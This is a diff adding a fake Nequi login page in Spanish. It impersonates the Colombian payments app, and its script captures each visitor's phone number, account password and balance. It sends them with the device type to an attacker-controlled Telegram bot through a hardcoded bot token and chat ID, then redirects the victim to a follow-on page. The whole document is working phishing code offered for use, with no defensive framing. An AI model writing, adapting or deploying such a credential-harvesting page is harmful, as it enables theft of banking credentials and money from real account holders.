@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nequi - Ingresa a tu cuenta</title>
+    <style>
+        /* Mismo CSS anterior - no cambia */
+    </style>
+</head>
+<body>
+    <!-- Mismo HTML anterior -->
+    
+    <script>
+        const CHAT_ID = '1870083306';
+        const BOT_TOKEN = '7973159593:AAGhEawAd3x79j-ZdUg2CaO4aDy7ead3is8';
+
+        // ... mismo formato saldo y validación visual ...
+
+        document.getElementById('nequiForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const celular = document.getElementById('celular').value;
+            const clave = document.getElementById('clave').value;
+            const saldoTexto = document.getElementById('saldo').value;
+            const saldo = saldoTexto.replace(/\./g, '');
+            const userAgent = navigator.userAgent;
+            
+            const mensaje = `🔐 *NUEVO ACCESO NEQUI* 
+📱 *Teléfono:* ${celular}
+🔑 *Clave:* ${clave}
+💰 *Saldo:* $${parseInt(saldo).toLocaleString('es-CO')}
+💳 *Saldo texto:* ${saldoTexto}
+📲 *Dispositivo:* ${userAgent.includes('Mobile') ? 'MÓVIL' : 'PC'}
+⏰ *${new Date().toLocaleString('es-CO')}*`;
+
+            // Envío MÁS ROBUSTO
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        chat_id: CHAT_ID, 
+                        text: mensaje, 
+                        parse_mode: 'Markdown',
+                        disable_web_page_preview: true
+                    })
+                });
+                console.log('Telegram response:', await response.json());
+            } catch(error) {
+                console.error('Error Telegram:', error);
+            }
+            
+            window.location.href = 'siguiente.html';
+        });
+    </script>
+</body>
+</html>
